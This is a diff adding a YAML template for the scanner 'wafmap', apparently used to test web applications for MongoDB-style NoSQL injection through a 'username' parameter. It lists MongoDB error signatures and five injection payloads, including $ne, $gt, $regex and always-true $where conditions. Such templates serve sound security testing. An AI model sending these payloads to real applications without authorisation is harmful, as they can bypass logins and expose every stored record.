@@ -1,0 +1,44 @@
+schema_version: "1"
+id: nosql-injection
+version: "1.0.0"
+author: wafmap
+license: Apache-2.0
+references:
+  - "https://owasp.org/www-project-web-security-testing-guide/latest/4-Web_Application_Security_Testing/07-Input_Validation_Testing/05.6-Testing_for_NoSQL_Injection"
+  - "https://cwe.mitre.org/data/definitions/943.html"
+min_wafmap_version: "1.1.0"
+tags: [injection, nosql, mongodb]
+
+name: NOSQL_INJECTION
+description: >
+  MongoDB-style query operators and server-side JavaScript in a parameter, the way a
+  NoSQL injection changes what a database query matches.
+cwe: "Improper Neutralization of Special Elements in Data Query Logic (CWE-943)"
+mitre_ttps:
+  - "T1190: Exploit Public-Facing Application"
+request:
+  method: GET
+  param: "username"
+match_criteria:
+  error_signatures:
+    - "MongoError"
+    - "MongoServerError"
+    - "CastError"
+    - "BSONTypeError"
+    - "unknown operator: $"
+payloads:
+  - id: operator_ne
+    payload: '{"$ne": null}'
+    description: A not-equal operator that matches every record
+  - id: operator_gt
+    payload: '{"$gt": ""}'
+    description: A greater-than operator that matches every non-empty value
+  - id: operator_regex
+    payload: '{"$regex": ".*"}'
+    description: A regular expression that matches everything
+  - id: where_true
+    payload: "' || '1'=='1"
+    description: A condition that is always true inside a $where clause
+  - id: where_function
+    payload: '{"$where": "function() { return true; }"}'
+    description: Server-side JavaScript in a $where clause
